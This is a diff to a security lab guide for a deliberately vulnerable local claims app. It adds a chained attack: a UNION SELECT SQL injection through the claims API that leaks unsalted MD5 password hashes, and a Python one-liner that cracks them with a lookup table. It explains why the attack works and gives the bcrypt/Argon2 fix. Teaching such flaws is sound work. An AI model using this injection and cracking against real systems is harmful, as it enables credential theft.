@@ -516,7 +516,7 @@ Every attack is run from the repository root, through the port-forward from Step
 | F04 A10 fail open | Send a token signed with any key | **Done** |
 | F07 A02 debug mode | Break the query and read the stack trace | **Done** |
 | F03 A07 no expiry | Show the token has no `exp` | **Done** |
-| F01 A04 MD5 | Look up a stored hash | *planned* |
+| F01 A04 MD5 | Steal the hashes with F05, then crack them | **Done** |
 | F08 A06 self-approval | Bob approves his own claim | *planned* |
 | F09 A09 no audit log | Show the log after F08 | *planned* |
 | F10 A08 pickle | Upload a pickle that runs a command | *planned* |
@@ -644,6 +644,29 @@ Evidence:
 ![Terminal: two logins give the same token; its payload holds only sub and role; /auth/me accepts it as alice](../evidence/ch-01/01-05-noexp.png)
 
 Why it works: `create_token` in `auth.py` (line 28) builds the claims without `exp`, so PyJWT has no expiry to enforce, and without `iat` nothing in the token records when it was issued. A token copied from a log, a browser or a laptop works until the signing key changes, and changing the key logs out every user at once. Changing Alice's password does not help either: the password is never part of the token. OWASP files this under A07 Authentication Failures. The fix is a short lifetime (`exp` of 15 to 60 minutes is common) plus a refresh step, so a stolen token is only useful for a short window.
+
+#### Attack 7: Stealing and cracking the passwords (F05 + F01, a chain)
+
+This attack chains two flaws. The SQL injection from Attack 1 pulls the password hashes out through the normal API, and MD5 gives the passwords up.
+
+```bash
+login() { curl -s -X POST http://localhost:8088/auth/login -H "Content-Type: application/json" -d '{"username": "alice", "password": "alice123"}' | python3 -c "import json,sys; print(json.load(sys.stdin)['access_token'])"; }
+T1=$(login)
+curl -s -G http://localhost:8088/claims --data-urlencode "status=x' UNION SELECT id, id, 0, password_hash, username FROM users --" -H "Authorization: Bearer $T1" | python3 -m json.tool | tee docs/evidence/ch-01/01-05-md5-leak.txt
+python3 -c "import hashlib,json,time; rows=json.load(open('docs/evidence/ch-01/01-05-md5-leak.txt')); t=time.time(); table={hashlib.md5(f'{n}{i}'.encode()).hexdigest(): f'{n}{i}' for n in ('alice','bob','carol','admin','password') for i in range(100000)}; print(f'{len(table):,} guesses hashed in {time.time()-t:.2f}s'); [print(r['status'], '->', table.get(r['description'], 'not found')) for r in rows]"
+```
+
+What each new piece does: `UNION SELECT` appends the rows of a second query to the first. It needs the same number of columns with compatible types, so `id, id, 0, password_hash, username` fills the five claim columns (`0` stands in for the amount, which must be a number). `--` turns the rest of the app's SQL, ` ORDER BY id`, into a comment. The Python line hashes 500,000 guesses that follow one common pattern (a name followed by a number up to 99,999), keeps them in a lookup table from hash to guess, and looks up each stolen hash. Real attackers use lists of billions of leaked passwords; this one is deliberately small.
+
+Evidence ([raw](../evidence/ch-01/01-05-md5-leak.txt)):
+
+- Alice's claims request returns three rows that are not claims: `carol`, `bob` and `alice`, each with a 32-character MD5 hash in the `description` field.
+- 500,000 guesses are hashed in about 0.3 seconds on a laptop, and all three hashes are found: `carol -> carol123`, `bob -> bob123`, `alice -> alice123`.
+- The rows come back in the order carol, bob, alice: the `--` also removed the app's `ORDER BY id`. The attacker's SQL replaced the app's, down to the sorting.
+
+![Terminal: a UNION injection returns usernames and MD5 hashes; half a million guesses in 0.3 s recover all three passwords](../evidence/ch-01/01-05-md5.png)
+
+Why it works: `hash_password` in `security.py` (line 13) uses MD5 with no salt. A hash cannot be reversed, but it does not need to be: MD5 is fast, so guessing is cheap, and without a per-user salt the same password always gives the same hash, which is what makes precomputed lookup tables work. OWASP files this under A04 Cryptographic Failures. Neither flaw alone gives up the passwords so easily; together they do. The fix is a deliberately slow, salted algorithm such as bcrypt or Argon2: a few milliseconds per login for the app, years instead of seconds for the attacker.
 
 6. Add a basic pipeline that stays green anyway (*planned*)
 7. Start `VULNERABILITIES.md` (*planned*)
